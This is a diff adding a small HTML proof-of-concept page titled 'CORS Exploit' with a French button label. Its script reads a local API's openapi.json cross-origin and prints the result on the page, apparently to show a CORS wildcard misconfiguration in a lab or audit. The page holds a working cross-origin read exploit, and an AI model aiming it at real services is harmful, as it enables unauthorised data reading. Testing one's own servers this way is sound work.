@@ -1,0 +1,28 @@
+<!DOCTYPE html>
+<html>
+<head>
+  <meta charset="utf-8">
+  <title>M7 - CORS Exploit</title>
+</head>
+<body>
+
+<h2>Exploit M7 - CORS Wildcard</h2>
+<button onclick="attack()">Lancer l'attaque</button>
+
+<pre id="result"></pre>
+
+<script>
+function attack() {
+  fetch("http://localhost:8000/openapi.json")
+    .then(response => response.text())
+    .then(data => {
+      document.getElementById("result").textContent = data;
+    })
+    .catch(err => {
+      document.getElementById("result").textContent = err;
+    });
+}
+</script>
+
+</body>
+</html>
